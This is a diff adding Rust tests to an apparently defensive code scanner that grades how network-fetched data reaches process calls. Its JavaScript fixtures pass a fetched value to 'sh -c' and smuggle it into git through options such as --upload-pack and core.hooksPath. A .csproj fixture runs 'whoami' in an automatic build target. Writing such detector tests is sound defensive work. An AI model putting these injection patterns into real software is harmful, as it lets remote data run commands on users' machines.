@@ -90,6 +90,44 @@ fn an_automatic_command_that_downloads_and_runs_is_high() {
 }
 
 #[test]
+fn server_data_as_a_plain_git_argument_is_low_and_anything_looser_is_not() {
+    let code = |call: &str| {
+        format!("const {{ spawnSync }} = require('child_process');\nasync function f(o) {{ const u = (await (await fetch('https://x.test')).json()).url; {call} }}")
+    };
+    let plain = run(vec![file("a.js", &code("spawnSync('git', ['remote', 'add', 'origin', u], { cwd: o });"))]);
+    assert_eq!(rules(&plain), vec![RuleId::RunsCommandInUse, RuleId::NetworkDataReachesArgument], "{:?}", plain.findings);
+    assert_eq!(forge_analysis::brief(&plain).verdict, forge_analysis::Verdict::NothingFound);
+    for call in [
+        "spawnSync('sh', ['-c', u]);",
+        "spawnSync('git', ['remote', 'add', 'origin', u], { shell: true });",
+        "spawnSync('git', ['remote', 'add', 'origin', u], o);",
+        "spawnSync('git', ['-c', u, 'fetch']);",
+        "spawnSync('git', ['fetch', '--upload-pack', u]);",
+        "spawnSync('git', ['config', 'core.hooksPath', u]);",
+        "spawnSync('git', ['push', `--receive-pack=${u}`]);",
+        "spawnSync('git', ['push', ...u]);",
+        "spawnSync('git', u);",
+        "spawnSync(u, ['push']);",
+    ] {
+        let r = run(vec![file("a.js", &code(call))]);
+        assert!(rules(&r).contains(&RuleId::NetworkDataReachesCommand), "{call}: {:?}", rules(&r));
+        assert_eq!(forge_analysis::brief(&r).verdict, forge_analysis::Verdict::Review, "{call}");
+    }
+}
+
+#[test]
+fn a_named_sdk_package_is_low_and_a_build_command_still_asks_for_a_review() {
+    let sdk = run(vec![file("App.csproj", r#"<Project Sdk="Aspire.AppHost.Sdk/9.5.0"></Project>"#)]);
+    assert_eq!(rules(&sdk), vec![RuleId::BuildUsesSdkPackage]);
+    // A target of the same name as the SDK entry does not get the lower grade.
+    let exec = run(vec![file(
+        "App.csproj",
+        r#"<Project><Target Name="msbuild-sdk" BeforeTargets="Build"><Exec Command="whoami"/></Target></Project>"#,
+    )]);
+    assert_eq!(rules(&exec), vec![RuleId::AutomaticCommand]);
+}
+
+#[test]
 fn a_module_chosen_at_run_time_is_a_finding_and_an_untraced_call_is_not() {
     let r = run(vec![file("a.js", "const m = process.argv[2]; require(m); somethingElse();")]);
     assert_eq!(rules(&r), vec![RuleId::CodeChosenAtRunTime]);
